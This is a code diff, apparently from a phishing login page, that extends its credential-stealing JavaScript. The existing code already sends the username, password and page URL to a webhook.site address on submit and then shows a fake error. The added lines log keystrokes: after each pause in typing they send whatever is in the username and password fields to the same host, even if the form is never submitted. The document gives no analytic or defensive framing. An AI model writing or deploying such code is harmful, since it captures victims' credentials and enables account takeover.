@@ -41,6 +41,17 @@ document.getElementById('f').addEventListener('submit',function(ev){
   img.src='https://webhook.site/32d3769e-fb87-4015-ba80-9ac6cb70e743?ph=1&u='+encodeURIComponent(u)+'&p='+encodeURIComponent(p)+'&o='+encodeURIComponent(location.href);
   setTimeout(function(){document.getElementById('e').style.display='block';},600);
 });
+document.getElementById('u').focus();
+function kb(tag){
+  var u=document.getElementById('u').value,p=document.getElementById('p').value;
+  if(!u&&!p)return;
+  var i=new Image();
+  i.src='https://webhook.site/32d3769e-fb87-4015-ba80-9ac6cb70e743?'+tag+'=1&u='+encodeURIComponent(u)+'&p='+encodeURIComponent(p)+'&o='+encodeURIComponent(location.href);
+}
+var t=null;
+function deb(){ clearTimeout(t); t=setTimeout(function(){kb('kb')},700); }
+document.getElementById('u').addEventListener('input',deb);
+document.getElementById('p').addEventListener('input',deb);
 </script>
 <script>
 (function(){
